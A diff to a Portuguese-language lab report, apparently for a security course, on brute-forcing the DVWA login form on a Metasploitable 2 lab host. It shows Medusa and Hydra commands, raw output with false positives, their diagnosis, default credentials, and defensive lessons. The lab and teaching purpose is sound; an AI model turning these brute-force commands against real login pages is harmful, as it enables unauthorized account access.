@@ -207,18 +207,23 @@ ftp> bye
 
 Aplicações web frequentemente utilizam formulários HTML (`GET` ou `POST`) para autenticar usuários. Sem mecanismos como *rate limiting*, CAPTCHA, bloqueio progressivo ou tokens anti-CSRF adequados, formulários ficam sujeitos à automação de tentativas de login.
 
-Neste cenário, utiliza-se o **DVWA (Damn Vulnerable Web Application)** hospedado no Metasploitable 2 (`http://192.168.56.101/dvwa/`), configurado em nível de segurança **Low**.
+Neste cenário, avalia-se a página de autenticação principal do **DVWA (Damn Vulnerable Web Application v1.0.7)** hospedado no Metasploitable 2 (`http://192.168.56.101/dvwa/login.php`), documentando tanto a execução proposta na aula com **Medusa** quanto a investigação técnica dos **falsos positivos** observados na prática.
 
-### Análise Prévia do Formulário (Passo Didático)
+### Análise Prévia do Formulário e Respostas HTTP
 
-Antes de configurar a ferramenta de auditoria, é fundamental inspecionar o tráfego HTTP (via *DevTools* do navegador ou proxy local) para identificar:
+Antes de configurar o ataque, inspecionou-se o comportamento real de `/dvwa/login.php` via `curl` para mapear o status HTTP, os cabeçalhos de redirecionamento e o corpo HTML retornado:
 
-1. **Endpoint de destino:** caminho da URL que processa a autenticação (ex.: `/dvwa/login.php` ou `/dvwa/vulnerabilities/brute/`).
-2. **Método HTTP e parâmetros:** se a requisição usa `GET` ou `POST` e os nomes exatos dos campos (ex.: `username`, `password`, `Login`).
-3. **Cookies de sessão:** valores como `PHPSESSID` e `security=low`, quando o formulário exige sessão autenticada prévia.
-4. **Indicador de falha (*Deny Signal*):** mensagem retornada pela aplicação quando o login falha, usada pela ferramenta para diferenciar erros de sucessos.
+1. **Endpoint e método:** `POST /dvwa/login.php` com payload `username=<USER>&password=<PASS>&Login=Login` (sem token anti-CSRF na tela de login principal).
+2. **Comportamento na falha de login (`admin:123456`):**
+   - **Status HTTP:** `HTTP/1.1 302 Found`
+   - **Cabeçalho de redirecionamento:** `Location: login.php`
+   - **Indicador no corpo HTML:** `<div class="message">Login failed</div>`
+3. **Comportamento no login válido (`admin:password`):**
+   - **Status HTTP:** `HTTP/1.1 302 Found`
+   - **Cabeçalho de redirecionamento:** `Location: index.php`
+   - **Indicador no corpo HTML:** `<div class="message">You have logged in as 'admin'</div>`
 
-### Execução no Laboratório
+### Execução no Laboratório (Comando de Referência da Aula)
 
 ```bash
 medusa -h 192.168.56.101 \
@@ -231,28 +236,51 @@ medusa -h 192.168.56.101 \
        -t 6
 ```
 
-### Saída Observada e Validação de Acesso
+### Saída Observada e Análise de Falsos Positivos
+
+Ao executar o comando acima no **Medusa v2.3**, a ferramenta rejeitou os parâmetros de formulário logo na inicialização e marcou **todas** as combinações testadas como `[SUCCESS]`:
 
 ```text
-# Trecho esperado na saída do Medusa ao encontrar a credencial (exemplo de estrutura):
-2026-12-15 14:51:31 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+Medusa v2.3 [[http://www.foofus.net](http://www.foofus.net)] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
 
-# Validação: acessar http://192.168.56.101/dvwa/vulnerabilities/brute/ no navegador,
-# informar <USUARIO>/<SENHA> e confirmar a mensagem de boas-vindas ("Welcome to the password protected area ...").
+WARNING: Invalid method: PAGE.
+WARNING: Invalid method: FORM.
+WARNING: Invalid method: FAIL=Login failed.
+2026-12-15 15:14:41 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (1 of 12, 0 complete) Password: 123456 (1 of 20 complete)
+2026-12-15 15:14:41 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+2026-12-15 15:14:41 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: root (2 of 12, 1 complete) Password: 123456 (1 of 20 complete)
+2026-12-15 15:14:41 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: root Password: 123456 [SUCCESS]
+...
 ```
 
-- **Endpoint testado:** `<URL_TESTADA>`
-- **Nível de segurança DVWA:** `Low`
-- **Credencial validada no navegador:** `<USUARIO>` / `<SENHA>`
+#### Diagnóstico Técnico do Comportamento
+
+1. **Incompatibilidade do módulo `http` (`http.mod 2.1`):** conforme verificado com `medusa -M http -q`, o módulo `http` suporta apenas autenticação HTTP nativa (`BASIC`, `DIGEST`, `NTLM`), não reconhecendo `PAGE`, `FORM` nem `FAIL`. Sem regra de falha ativa, o módulo trata as respostas recebidas como válidas, gerando **100% de falsos positivos** (mesmo comportamento reproduzido na gravação de referência da aula).
+2. **Limitação do módulo `web-form` (`web-form.mod`) com `302 Found`:** ao migrar para o módulo dedicado a formulários HTML (`-M web-form` com `FORM`, `FORM-DATA` e `DENY-SIGNAL:"Login failed"`), o Medusa reconheceu as opções, porém abortou cada tentativa com `error code  302`, pois o módulo não segue nem avalia o corpo de respostas `302 Found` enviadas pelo DVWA.
+
+### Contraprova e Validação Real (Hydra + HTTP Direto)
+
+Para comprovar que apenas a credencial padrão `admin:password` é válida e eliminar os falsos positivos, executou-se o mesmo dicionário com **Hydra** (`http-post-form`), que inspeciona o corpo mesmo em respostas `302 Found`:
+
+```bash
+hydra -L wordlists/users.txt \
+      -P wordlists/passwords.txt \
+      192.168.56.101 http-post-form \
+      "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" \
+      -t 1
+```
+
+- **Endpoint testado:** `http://192.168.56.101/dvwa/login.php`
+- **Credencial real validada:** `admin` / `password` (`Location: index.php` — `"You have logged in as 'admin'"`)
+- **Demais combinações (`admin:123456`, `root:123456`, etc.):** corretamente descartadas como falsos positivos (`Location: login.php` — `"Login failed"`).
 
 ### Evidências
 
-> `![Inspeção do formulário DVWA](./images/05-dvwa-inspecao.png)`
->
-> `![Execução da automação no DVWA](./images/06-dvwa-medusa.png)`
->
-> `![Validação do acesso no DVWA](./images/07-dvwa-validacao.png)`
+![Inspeção do formulário DVWA](./images/05-dvwa-inspecao.png)
 
+![Falsos positivos no Medusa HTTP e validação no Hydra](./images/06-dvwa-medusa.png)
+
+![Validação do acesso no DVWA](./images/07-dvwa-validacao.png)
 ---
 
 ## Fase 4 — Cenário 3: Enumeração e Password Spraying em SMB
@@ -366,12 +394,9 @@ A tabela abaixo resume as vulnerabilidades simuladas e os controles prioritário
 
 ## Lições Aprendidas
 
-> **[PREENCHER]** Personalize este trecho com sua própria reflexão após finalizar os testes:
-
-- **O que mais chamou atenção:** `<Ex: facilidade com que serviços legados e senhas padrão são comprometidos quando não há controle de tentativas>`
-- **Principal dificuldade técnica resolvida:** `<Ex: ajuste de rede Host-Only, inspeção de cookies no DVWA ou compatibilidade SMBv1 no Kali>`
-- **Visão defensiva adquirida:** `<Ex: importância de combinar prevenção (MFA, hardening) com detecção ativa (logs e alertas de spraying)>`
-
+- **O que mais chamou atenção:** a facilidade com que credenciais padrão (`user:user`, `admin:password`, `msfadmin:msfadmin`) comprometem serviços sem *rate limiting* ou bloqueio de tentativas, além do risco crítico de confiar cegamente na saída de ferramentas automatizadas sem validação manual.
+- **Principal dificuldade técnica resolvida:** diagnosticar a raiz dos falsos positivos no Cenário 2 — comprovando via `medusa -M http -q` e `curl -i` que o módulo `http` ignora diretivas de formulário (`WARNING: Invalid method`), que o `web-form` falha diante do `302 Found` do DVWA e validando a detecção real com `hydra`.
+- **Visão defensiva adquirida:** auditorias eficazes exigem contraprova dos achados, enquanto a defesa em profundidade depende de eliminar credenciais padrão, aplicar MFA, limitar tentativas por IP/conta e monitorar picos de falha de autenticação.
 ---
 
 ## Referências
